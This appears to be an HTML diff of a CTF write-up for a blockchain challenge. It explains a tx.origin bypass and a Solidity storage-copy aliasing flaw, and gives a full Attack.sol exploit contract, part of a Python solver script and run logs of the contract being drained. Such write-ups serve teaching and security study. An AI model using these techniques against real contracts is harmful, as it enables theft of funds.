+<h2 id="en-two-locks-before-we-can-touch-the-treasure">Two locks before we can touch the treasure</h2>
+<h3 id="en-the-statement-guarded-by-txorigin">The statement guarded by <code>tx.origin</code></h3>
+<p>First barrier: we can&rsquo;t descend into the crypt as long as <code>_statementClosed</code> isn&rsquo;t <code>true</code>. The relevant functions are:</p>
+<div class="code-block" data-lang="solidity"><div class="code-head"><span class="code-lang">solidity</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">function</span><span class="w"> </span><span class="nv">submitStatement</span><span class="p">()</span><span class="w"> </span><span class="kt">external</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">require</span><span class="p">(</span><span class="k">tx.origin</span><span class="w"> </span><span class="o">==</span><span class="w"> </span>guest<span class="p">,</span><span class="w"> </span><span class="s2">&quot;origin mismatch&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="kt">require</span><span class="p">(</span><span class="k">msg.sender</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span>guest<span class="p">,</span><span class="w"> </span><span class="s2">&quot;invalid submitter&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="kt">require</span><span class="p">(</span><span class="o">!</span>_statementClosed<span class="p">,</span><span class="w"> </span><span class="s2">&quot;statement closed&quot;</span><span class="p">);</span>
+
+<span class="w">    </span>_statementAuthor<span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">msg.sender</span><span class="p">;</span>
+<span class="p">}</span>
+
+<span class="kt">function</span><span class="w"> </span><span class="nv">closeStatement</span><span class="p">()</span><span class="w"> </span><span class="kt">external</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">require</span><span class="p">(</span><span class="k">tx.origin</span><span class="w"> </span><span class="o">==</span><span class="w"> </span>guest<span class="p">,</span><span class="w"> </span><span class="s2">&quot;origin mismatch&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="kt">require</span><span class="p">(</span><span class="k">msg.sender</span><span class="w"> </span><span class="o">==</span><span class="w"> </span>_statementAuthor<span class="p">,</span><span class="w"> </span><span class="s2">&quot;unknown statement&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="kt">require</span><span class="p">(</span><span class="o">!</span>_statementClosed<span class="p">,</span><span class="w"> </span><span class="s2">&quot;statement closed&quot;</span><span class="p">);</span>
+
+<span class="w">    </span>_statementClosed<span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="kt">true</span><span class="p">;</span>
+<span class="p">}</span></code></pre></div>
+<p><code>guest</code> is the player&rsquo;s immutable address (<code>playerAddress</code>), i.e. our EOA wallet. The constraints read as follows:</p>
 <ul>
-<li><code>challenges/blockchain/the-casbah-wraith/solve.py</code> — solveur complet (PoW, launch, déploiement d&rsquo;<code>Attack</code>, exploit, vérification, <code>/flag</code>).</li>
-<li><code>challenges/blockchain/the-casbah-wraith/exploit/Attack.sol</code> — contrat d&rsquo;attaque.</li>
-<li><code>challenges/blockchain/the-casbah-wraith/exploit/foundry.toml</code> — configuration Forge pour compiler/déployer <code>Attack.sol</code>.</li>
+<li><code>submitStatement</code> requires <code>tx.origin == guest</code> <strong>and</strong> <code>msg.sender != guest</code>;</li>
+<li><code>closeStatement</code> requires <code>tx.origin == guest</code> <strong>and</strong> <code>msg.sender == _statementAuthor</code>.</li>
 </ul>
+<p>In other words, the call has to <strong>originate</strong> from our wallet so that <code>tx.origin</code> is our address, but <strong>reach</strong> the contract through another contract so that <code>msg.sender</code> differs from our EOA. That&rsquo;s the classic <code>tx.origin</code> trap: if the player calls a third-party contract, that contract can act on <code>CasbahCrypt</code> while still carrying <code>tx.origin == guest</code>.</p>
+<p>So the solution is to deploy a small <code>Attack</code> contract from our wallet and have our wallet call <code>Attack</code>. Inside, <code>Attack</code> talks directly to <code>CasbahCrypt</code>:</p>
+<ol>
+<li><code>Attack</code> calls <code>submitStatement()</code> → <code>tx.origin = player</code>, <code>msg.sender = Attack</code> → <code>_statementAuthor = Attack</code>;</li>
+<li><code>Attack</code> calls <code>closeStatement()</code> → <code>msg.sender = Attack == _statementAuthor</code> → <code>_statementClosed = true</code>.</li>
+</ol>
+<p>Both conditions hold in the same transaction, without our EOA ever calling <code>CasbahCrypt</code> directly.</p>
+<h3 id="en-the-real-tomb-isnt-empty">The real tomb isn&rsquo;t empty</h3>
+<p>Once <code>_statementClosed</code> is true, we can descend into the crypt:</p>
+<ul>
+<li><code>enterWing(wing)</code> copies the chosen wing into <code>_crypt</code> (the root) and sets <code>_descentStage</code> to 1;</li>
+<li><code>exhume(alcove)</code> copies the chosen alcove into <code>_crypt</code>, sets <code>_descentStage</code> to 2, then checks:</li>
+</ul>
+<div class="code-block" data-lang="solidity"><div class="code-head"><span class="code-lang">solidity</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">require</span><span class="p">(</span>_crypt<span class="p">.</span>epitaph<span class="w"> </span><span class="o">==</span><span class="w"> </span>_TRUE_EPITAPH<span class="p">,</span><span class="w"> </span><span class="s2">&quot;wrong tomb&quot;</span><span class="p">);</span>
+<span class="kt">require</span><span class="p">(</span>_crypt<span class="p">.</span>ward<span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="m m-Decimal">0</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;the ward still holds&quot;</span><span class="p">);</span>
+<span class="kt">require</span><span class="p">(</span>_crypt<span class="p">.</span>seal<span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="kt">bytes32</span><span class="p">(</span><span class="m m-Decimal">0</span><span class="p">),</span><span class="w"> </span><span class="s2">&quot;the seal remains&quot;</span><span class="p">);</span>
+
+<span class="p">(</span><span class="kt">bool</span><span class="w"> </span><span class="nv">success</span><span class="p">,</span><span class="w"> </span><span class="p">)</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="kt">payable</span><span class="p">(</span>guest<span class="p">).</span>call<span class="p">{</span>value<span class="o">:</span><span class="w"> </span><span class="kt">address</span><span class="p">(</span><span class="kt">this</span><span class="p">).</span>balance<span class="p">}(</span><span class="s2">&quot;&quot;</span><span class="p">);</span></code></pre></div>
+<p>The real tomb is in the south wing (<code>wing = 1</code>), alcove <code>0</code>. Its epitaph is <code>keccak256("SHELLMATES_BSIDES_ALGIERS_CASBAH")</code>, but its <code>ward</code> is <code>1</code> and its <code>seal</code> is <code>keccak256(abi.encode(epitaph, 0xB51D35))</code>, so non-zero. No function in the contract lets us modify those fields directly…</p>
+<p>…except that <code>enterWing</code> and <code>exhume</code> perform a <strong>struct copy containing a dynamic array</strong>:</p>
+<div class="code-block" data-lang="solidity"><div class="code-head"><span class="code-lang">solidity</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>_crypt<span class="w"> </span><span class="o">=</span><span class="w"> </span>_crypt<span class="p">.</span>alcoves<span class="p">[</span>wing<span class="p">];</span><span class="w">   </span><span class="c1">// enterWing</span>
+_crypt<span class="w"> </span><span class="o">=</span><span class="w"> </span>_crypt<span class="p">.</span>alcoves<span class="p">[</span>alcove<span class="p">];</span><span class="w"> </span><span class="c1">// exhume</span></code></pre></div>
+<p>The source of the copy is an element located <strong>inside</strong> the destination array. That&rsquo;s where the flaw lives: the deep copy isn&rsquo;t atomic, and writes to the destination overwrite the source along the way. As it happens, that&rsquo;s exactly what we need: <code>ward</code> and <code>seal</code> end up zero while the right epitaph survives.</p>
+<h2 id="en-how-solidity-lays-the-tombs-out-in-storage">How Solidity lays the tombs out in storage</h2>
+<p>To understand what happens during the copies, we need the storage layout of <code>CasbahCrypt</code>. <code>immutable</code> variables don&rsquo;t take a slot. Everything else is laid out like this:</p>
+<ul>
+<li><strong>slot 0</strong>: <code>_statementAuthor</code> (20 bytes) + <code>_statementClosed</code> (1 byte) + <code>_descentStage</code> (1 byte), all packed into the same slot;</li>
+<li><strong>slot 1</strong>: <code>_crypt.epitaph</code>;</li>
+<li><strong>slot 2</strong>: <code>_crypt.alcoves.length</code>;</li>
+<li><strong>slot 3</strong>: <code>_crypt.ward</code>;</li>
+<li><strong>slot 4</strong>: <code>_crypt.seal</code>.</li>
+</ul>
+<p>The elements of <code>_crypt.alcoves</code> (the two wings) start at:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>B = keccak256(abi.encode(uint256(2)))</code></pre></div>
+<p>Each <code>Tomb</code> takes 4 slots (epitaph, <code>alcoves</code> array length, ward, seal):</p>
+<ul>
+<li>north wing (<code>wing = 0</code>): <code>B + 0 .. B + 3</code>;</li>
+<li>south wing (<code>wing = 1</code>): <code>B + 4 .. B + 7</code>.</li>
+</ul>
+<p>The south wing has its own <code>alcoves</code> array whose length sits in slot <code>B + 5</code>, and whose data (the two tombs) starts at:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>C1 = keccak256(abi.encode(B + 5))</code></pre></div>
+<ul>
+<li>tomb 0 (the real one): <code>C1 + 0 .. C1 + 3</code> = <code>[TRUE_EPITAPH, 0, 1, seal]</code>;</li>
+<li>tomb 1 (the fake one): <code>C1 + 4 .. C1 + 7</code> = <code>[FALSE_SOUTH_B, 0, 1, seal]</code>.</li>
+</ul>
+<p>For a storage → storage assignment of a struct containing a dynamic array, Solidity performs a deep copy, member by member. The observed order, which explains everything, is:</p>
+<ol>
+<li><code>epitaph</code>;</li>
+<li>the dynamic array <code>alcoves</code> (resized, then copied element by element — recursively for nested <code>Tomb</code> structs);</li>
+<li><code>ward</code>;</li>
+<li><code>seal</code>.</li>
+</ol>
+<h2 id="en-the-copy-that-eats-its-own-source">The copy that eats its own source</h2>
+<h3 id="en-enterwing1-descending-into-the-south-wing"><code>enterWing(1)</code>: descending into the south wing</h3>
+<p>We copy the south wing (<code>B + 4</code>) into the root (<code>slots 1..4</code>).</p>
+<ol>
+<li><code>_crypt.epitaph = SOUTH_WING</code>, read at <code>B + 4</code>.</li>
+<li>The root&rsquo;s <code>_crypt.alcoves</code> array already has length 2, just like the south wing&rsquo;s. Its data base therefore stays at <code>B</code>, and the loop copies the two leaves from <code>C1</code> to <code>B</code>:
+   - leaf 0 (<code>TRUE</code>, <code>ward = 1</code>, non-zero <code>seal</code>) is copied into <code>B + 0..3</code>;
+   - leaf 1 (<code>FALSE_SOUTH_B</code>) is copied into <code>B + 4..7</code>… <strong>which overwrites the south wing descriptor itself</strong>, since that descriptor lives precisely at <code>B + 4..7</code>.</li>
+<li>Then, to copy <code>ward</code> and <code>seal</code> from the source wing, the compiler reads <code>B + 6</code> and <code>B + 7</code>. But those slots were just overwritten by the copy of leaf 1 (and the nested resize zeroed its fields). The root therefore picks up <code>ward = 0</code> and <code>seal = 0</code>.</li>
+</ol>
+<p>The key point: <strong>after <code>enterWing(1)</code>, the real tomb now lives in <code>_crypt.alcoves[0]</code></strong> (<code>B + 0..3</code>), with its <code>TRUE_EPITAPH</code>, its <code>ward = 1</code> and its original <code>seal</code>. We did copy it as an element of the root array.</p>
+<p>Local check with a debug contract exposing the state of <code>_crypt</code>:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>=== after debugEnter(1)
+root.epitaph      = 0x8ea192...  (SOUTH_WING)
+root.alcoves.len  = 2
+root.ward         = 0
+root.seal         = 0
+root.alcoves[0].epitaph = 0x80f72c... (TRUE_EPITAPH)
+root.alcoves[0].len     = 0
+root.alcoves[0].ward    = 1
+root.alcoves[0].seal    = 0x84b8f7...
+root.alcoves[1].epitaph = FALSE_SOUTH_B
+root.alcoves[1].ward    = 0
+root.alcoves[1].seal    = 0</code></pre></div>
+<h3 id="en-exhume0-exhuming-the-real-tomb"><code>exhume(0)</code>: exhuming the real tomb</h3>
+<p>We now copy <code>_crypt.alcoves[0]</code> (the real tomb, sitting at <code>B + 0..3</code>) into the root.</p>
+<ol>
+<li><code>_crypt.epitaph = source.epitaph</code> → the root receives <code>TRUE_EPITAPH</code>, because <code>B + 0</code> is still intact at that moment.</li>
+<li>We copy <code>source.alcoves</code> (length 0) into <code>_crypt.alcoves</code> (length 2). Solidity therefore has to <strong>shrink</strong> the array from 2 to 0. To do so it sets the length to 0 and <strong>clears the old elements</strong> by zeroing <code>B + 0 .. B + 7</code>.
+   - Problem: the copy source is precisely <code>B + 0..3</code>. The cleanup therefore wipes <code>source.ward</code> (<code>B + 2</code>) and <code>source.seal</code> (<code>B + 3</code>) <strong>before</strong> they get copied.</li>
+<li><code>_crypt.ward = source.ward</code> → reads <code>B + 2</code>, now <code>0</code>.</li>
+<li><code>_crypt.seal = source.seal</code> → reads <code>B + 3</code>, now <code>0</code>.</li>
+</ol>
+<p>Result in the root:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>_crypt.epitaph = TRUE_EPITAPH
+_crypt.ward    = 0
+_crypt.seal    = 0</code></pre></div>
+<p>All three <code>require</code>s pass, and the contract sends its entire balance (<code>10 ether</code>) to <code>guest</code>, i.e. our wallet. <code>Setup.isSolved()</code> then returns <code>true</code>.</p>
+<h3 id="en-reading-the-slots-after-the-attack">Reading the slots after the attack</h3>
+<p>With Anvil and Forge, we can deploy <code>Setup</code> with 10 ether and watch the target contract&rsquo;s slots (slots 0 to 4):</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>--- initial
+slot 0: 0x0000...0000   (auteur bool uint8 à 0)
+slot 1: 0x7d713c1f...   (keccak256(&quot;THE_CASBAH&quot;))
+slot 2: 0x0000...0002   (longueur 2 : les deux ailes)
+slot 3: 0x0000...0000
+slot 4: 0x0000...0000
+
+--- après enterWing(1)
+slot 0: 0x...0101&lt;Attack&gt;   (closed=1, descentStage=1)
+slot 1: 0x8ea1921c...       (SOUTH_WING)
+slot 2: 0x0000...0002
+slot 3: 0x0000...0000
+slot 4: 0x0000...0000
+
+--- après exhume(0)
+slot 0: 0x...0201&lt;Attack&gt;   (closed=1, descentStage=2)
+slot 1: 0x80f72cca...       (TRUE_EPITAPH)
+slot 2: 0x0000...0000
+slot 3: 0x0000...0000
+slot 4: 0x0000...0000</code></pre></div>
+<p>And <code>isSolved()</code> flips to <code>true</code>, with <code>balance = 0</code>.</p>
+<h2 id="en-the-attack-contract">The attack contract</h2>
+<p>The complete contract is provided in <code>challenges/blockchain/the-casbah-wraith/exploit/Attack.sol</code>:</p>
+<div class="code-block" data-lang="solidity"><div class="code-head"><span class="code-lang">solidity</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>interface<span class="w"> </span>ICasbahCrypt<span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">function</span><span class="w"> </span><span class="nv">submitStatement</span><span class="p">()</span><span class="w"> </span><span class="kt">external</span><span class="p">;</span>
+<span class="w">    </span><span class="kt">function</span><span class="w"> </span><span class="nv">closeStatement</span><span class="p">()</span><span class="w"> </span><span class="kt">external</span><span class="p">;</span>
+<span class="w">    </span><span class="kt">function</span><span class="w"> </span><span class="nv">enterWing</span><span class="p">(</span><span class="kt">uint256</span><span class="w"> </span><span class="nv">wing</span><span class="p">)</span><span class="w"> </span><span class="kt">external</span><span class="p">;</span>
+<span class="w">    </span><span class="kt">function</span><span class="w"> </span><span class="nv">exhume</span><span class="p">(</span><span class="kt">uint256</span><span class="w"> </span><span class="nv">alcove</span><span class="p">)</span><span class="w"> </span><span class="kt">external</span><span class="p">;</span>
+<span class="p">}</span>
+
+<span class="k">contract</span><span class="w"> </span><span class="ni">Attack</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span>ICasbahCrypt<span class="w"> </span><span class="kt">public</span><span class="w"> </span>immutable<span class="w"> </span>target<span class="p">;</span>
+<span class="w">    </span><span class="kt">address</span><span class="w"> </span><span class="k">public </span><span class="nv">immutable</span><span class="w"> </span>owner<span class="p">;</span>
+
+<span class="w">    </span><span class="kt">constructor</span><span class="p">(</span><span class="kt">address</span><span class="w"> </span><span class="nv">target_</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span>target<span class="w"> </span><span class="o">=</span><span class="w"> </span>ICasbahCrypt<span class="p">(</span>target_<span class="p">);</span>
+<span class="w">        </span>owner<span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">msg.sender</span><span class="p">;</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="kt">function</span><span class="w"> </span><span class="nv">exploit</span><span class="p">()</span><span class="w"> </span><span class="kt">external</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="kt">require</span><span class="p">(</span><span class="k">msg.sender</span><span class="w"> </span><span class="o">==</span><span class="w"> </span>owner<span class="p">,</span><span class="w"> </span><span class="s2">&quot;owner&quot;</span><span class="p">);</span>
+
+<span class="w">        </span><span class="c1">// tx.origin == owner (the player) but msg.sender == address(this).</span>
+<span class="w">        </span>target<span class="p">.</span>submitStatement<span class="p">();</span>
+<span class="w">        </span>target<span class="p">.</span>closeStatement<span class="p">();</span>
+
+<span class="w">        </span><span class="c1">// Descend into the south wing, then exhume the real tomb.</span>
+<span class="w">        </span>target<span class="p">.</span>enterWing<span class="p">(</span><span class="m m-Decimal">1</span><span class="p">);</span>
+<span class="w">        </span>target<span class="p">.</span>exhume<span class="p">(</span><span class="m m-Decimal">0</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span></code></pre></div>
+<p>Everything fits in a single <code>exploit()</code> transaction sent from the player&rsquo;s wallet. The <code>require(msg.sender == owner)</code> simply prevents a third party from triggering the exploit before us; <code>owner</code> is the wallet that deployed <code>Attack</code>, i.e. our player.</p>
+<h2 id="en-the-portal-the-pow-and-the-full-run">The portal, the PoW and the full run</h2>
+<p>The portal at <code>https://blockchain-casbah-wraith.challenges.bsides.shellmates.club/</code> works like the one from <code>The BSides Secret</code>:</p>
+<ul>
+<li><code>GET /challenge</code> returns <code>{"challenge":"s.&lt;d_b64&gt;.&lt;x_b64&gt;"}</code>;</li>
+<li>we must compute <code>d</code> iterations of <code>x = 1 XOR pow(x, 2^1277, 2^1279 - 1)</code> (with <code>d = 10000</code>) and send back <code>s.</code> + base64 of <code>x</code> encoded on 160 bytes;</li>
+<li><code>POST /solution</code> with <code>{"solution": "..."}</code> unlocks the launch;</li>
+<li><code>POST /launch</code> creates the Anvil instance and returns <code>RPC_URL</code>, <code>PRIVKEY</code>, <code>SETUP_CONTRACT_ADDR</code>, <code>WALLET_ADDR</code>;</li>
+<li>once the contract is solved, <code>GET /flag</code> returns the flag.</li>
+</ul>
+<p>The <code>solve.py</code> script does all the work: it solves the PoW, reads <code>TARGET()</code> and <code>playerAddress()</code> on <code>Setup</code>, deploys <code>Attack</code> with <code>forge create</code>, calls <code>exploit()</code> with <code>cast send</code>, checks that the target balance is zero and <code>isSolved()</code> is <code>true</code>, then requests the flag. Run it from the challenge directory:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nb">cd</span><span class="w"> </span>/home/marouane/Downloads/bsidesCTF/challenges/blockchain/the-casbah-wraith
+python3<span class="w"> </span>solve.py</code></pre></div>
+<p>Here is the excerpt from the actual run:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[1] Récupération du challenge PoW
+    challenge : s.AAAnEA==.EgK4u9365n1SSuy8tTebuA==
+    PoW résolu en 6.6s
+[2] /solution : 200 {&quot;message&quot;:&quot;Challenge solved successfully&quot;}
+[3] /launch : 200
+    RPC    : https://blockchain-casbah-wraith.challenges.bsides.shellmates.club/ee3cbcf8-...?token=...
+    SETUP  : 0x106297023816A22EDE286B79755d935C982cc0EC
+    WALLET : 0x3b430Ad20352108DE1cBe569C8Cc289B437EdD49
+[4] TARGET = 0xbb51164f152F879433fDF22705933327e68056D6
+    playerAddress = 0x3b430Ad20352108DE1cBe569C8Cc289B437EdD49
+    balance cible avant = 10000000000000000000 wei
+[5] Déploiement du contrat Attack depuis le wallet joueur...
+    Deployed to: 0x8c4d0C5063025BCAD98b8d756A5DC64a0E489b05
+[6] Appel de Attack.exploit() depuis le wallet joueur...
+    balance cible après = 0 wei
+    isSolved = true
+[7] GET /flag ...
+    /flag : 200 {&quot;flag&quot;:&quot;shellmates{TrUst_bYt3COD3_Not_coMp1LEr_Prom1Ses}&quot;,&quot;message&quot;:&quot;Congratulations!&quot;,&quot;success&quot;:true}
+
+FLAG: shellmates{TrUst_bYt3COD3_Not_coMp1LEr_Prom1Ses}</code></pre></div>
+<p>After the attack, the target contract&rsquo;s slots on the remote instance confirm the expected state:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>slot 0: 0x0000000000000000000002018c4d0c5063025bcad98b8d756a5dc64a0e489b05
+slot 1: 0x80f72ccaa7c519e69aa470239d21eb0f21479e7241cfdffd45d2642a38fa2925
+slot 2: 0x0000000000000000000000000000000000000000000000000000000000000000
+slot 3: 0x0000000000000000000000000000000000000000000000000000000000000000
+slot 4: 0x0000000000000000000000000000000000000000000000000000000000000000
+balance = 0</code></pre></div>
+<p>Slot 0 indeed holds the <code>Attack</code> contract address (<code>8c4d...9b05</code>), <code>_statementClosed = 1</code>, <code>_descentStage = 2</code>; slot 1 is <code>_TRUE_EPITAPH</code>, and <code>alcoves.length</code>, <code>ward</code> and <code>seal</code> are all zero.</p>
+<p>Worth noting: the portal returns the same flag text here as for <code>The BSides Secret</code> (id 88), probably because the author or infrastructure reused the same configuration. It really is the direct response from <strong>this</strong> challenge&rsquo;s <code>/flag</code> endpoint after <code>isSolved() == true</code>. Incidentally, the comment <code>// [TODO]: replace with the fixed version: 0.8.28</code> in <code>CasbahCrypt.sol</code> is misleading: the CBOR metadata of the deployed bytecode says <code>solc 0.8.28</code>, and the observed copy behaviour is still exploitable. What matters is the code that was actually deployed and how it behaves, not the comments.</p>
+<h2 id="en-the-solve-script">The solve script</h2>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">The Casbah Wraith (blockchain, id 89) — solveur automatique.</span>
+
+<span class="sd">Déroulé :</span>
+<span class="sd">  1. GET /challenge -&gt; PoW pwn.red (même algo que The BSides Secret :</span>
+<span class="sd">     itérer d fois x = 1 ^ pow(x, 2^1277, 2^1279-1)).</span>
+<span class="sd">  2. POST /solution -&gt; débloque le lancement.</span>
+<span class="sd">  3. POST /launch -&gt; récupère RPC_URL, PRIVKEY, SETUP_CONTRACT_ADDR, WALLET_ADDR.</span>
+<span class="sd">  4. On lit TARGET() sur Setup.</span>
+<span class="sd">  5. On déploie le contrat Attack depuis le wallet joueur, puis on appelle</span>
+<span class="sd">     Attack.exploit() depuis ce même wallet :</span>
+<span class="sd">       - submitStatement() : tx.origin == guest, msg.sender == Attack != guest</span>
+<span class="sd">         =&gt; _statementAuthor = Attack ;</span>
+<span class="sd">       - closeStatement()  : msg.sender == Attack == _statementAuthor</span>
+<span class="sd">         =&gt; _statementClosed = true ;</span>
+<span class="sd">       - enterWing(1)      : copie l&#39;aile sud dans _crypt ;</span>
+<span class="sd">       - exhume(0)         : copie le vrai tombeau dans _crypt. La copie du</span>
+<span class="sd">         tableau dynamique vide d&#39;abord l&#39;ancien tableau (les 2 alcôves),</span>
+<span class="sd">         ce qui met ward et seal de la source à zéro avant leur copie.</span>
+<span class="sd">         Les requires passent et les 10 ether sont envoyés au guest.</span>
+<span class="sd">  6. On vérifie Setup.isSolved() == true, puis GET /flag -&gt; flag CTFd.</span>
+
+<span class="sd">Prérequis : python3, requests, gmpy2 (optionnel), forge/cast (Foundry).</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">base64</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">json</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">os</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">re</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">subprocess</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">time</span>
+
+<span class="kn">import</span><span class="w"> </span><span class="nn">requests</span>
+
+<span class="k">try</span><span class="p">:</span>
+    <span class="kn">import</span><span class="w"> </span><span class="nn">gmpy2</span>
+<span class="k">except</span> <span class="ne">ImportError</span><span class="p">:</span>
+    <span class="n">gmpy2</span> <span class="o">=</span> <span class="kc">None</span>
+
+<span class="n">BASE</span> <span class="o">=</span> <span class="s2">&quot;https://blockchain-casbah-wraith.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">HERE</span> <span class="o">=</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">))</span>
+<span class="n">EXPLOIT_DIR</span> <span class="o">=</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">HERE</span><span class="p">,</span> <span class="s2">&quot;exploit&quot;</span><span class="p">)</span>
+<span class="n">E_S</span> <span class="o">=</span> <span class="p">(</span><span class="mi">1</span> <span class="o">&lt;&lt;</span> <span class="mi">1279</span><span class="p">)</span> <span class="o">-</span> <span class="mi">1</span>
+<span class="n">E_E</span> <span class="o">=</span> <span class="mi">1</span> <span class="o">&lt;&lt;</span> <span class="mi">1277</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">solve_pow</span><span class="p">(</span><span class="n">challenge</span><span class="p">:</span> <span class="nb">str</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="nb">str</span><span class="p">:</span>
+    <span class="n">ver</span><span class="p">,</span> <span class="n">d_b64</span><span class="p">,</span> <span class="n">x_b64</span> <span class="o">=</span> <span class="n">challenge</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&quot;.&quot;</span><span class="p">)</span>
+    <span class="k">assert</span> <span class="n">ver</span> <span class="o">==</span> <span class="s2">&quot;s&quot;</span>
+    <span class="n">d</span> <span class="o">=</span> <span class="nb">int</span><span class="o">.</span><span class="n">from_bytes</span><span class="p">(</span><span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="n">d_b64</span><span class="p">),</span> <span class="s2">&quot;big&quot;</span><span class="p">)</span>
+    <span class="n">x</span> <span class="o">=</span> <span class="nb">int</span><span class="o">.</span><span class="n">from_bytes</span><span class="p">(</span><span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="n">x_b64</span><span class="p">),</span> <span class="s2">&quot;big&quot;</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">gmpy2</span> <span class="ow">is</span> <span class="ow">not</span> <span class="kc">None</span><span class="p">:</span>
+        <span class="n">x</span> <span class="o">=</span> <span class="n">gmpy2</span><span class="o">.</span><span class="n">mpz</span><span class="p">(</span><span class="n">x</span><span class="p">)</span>
+        <span class="n">e</span> <span class="o">=</span> <span class="n">gmpy2</span><span class="o">.</span><span class="n">mpz</span><span class="p">(</span><span class="n">E_E</span><span class="p">)</span>
+        <span class="n">mod</span> <span class="o">=</span> <span class="n">gmpy2</span><span class="o">.</span><span class="n">mpz</span><span class="p">(</span><span class="n">E_S</span><span class="p">)</span>
+        <span class="k">for</span> <span class="n">_</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="n">d</span><span class="p">):</span>
+            <span class="n">x</span> <span class="o">=</span> <span class="n">gmpy2</span><span class="o">.</span><span class="n">mpz</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span> <span class="o">^</span> <span class="n">gmpy2</span><span class="o">.</span><span class="n">powmod</span><span class="p">(</span><span class="n">x</span><span class="p">,</span> <span class="n">e</span><span class="p">,</span> <span class="n">mod</span><span class="p">)</span>
+        <span class="n">x</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">x</span><span class="p">)</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="k">for</span> <span class="n">_</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="n">d</span><span class="p">):</span>
+            <span class="n">x</span> <span class="o">=</span> <span class="mi">1</span> <span class="o">^</span> <span class="nb">pow</span><span class="p">(</span><span class="n">x</span><span class="p">,</span> <span class="n">E_E</span><span class="p">,</span> <span class="n">E_S</span><span class="p">)</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">x</span><span class="o">.</span><span class="n">to_bytes</span><span class="p">((</span><span class="mi">1279</span> <span class="o">+</span> <span class="mi">7</span><span class="p">)</span> <span class="o">//</span> <span class="mi">8</span><span class="p">,</span> <span class="s2">&quot;big&quot;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="s2">&quot;s.&quot;</span> <span class="o">+</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64encode</span><span class="p">(</span><span class="n">out</span><span class="p">)</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span>
+
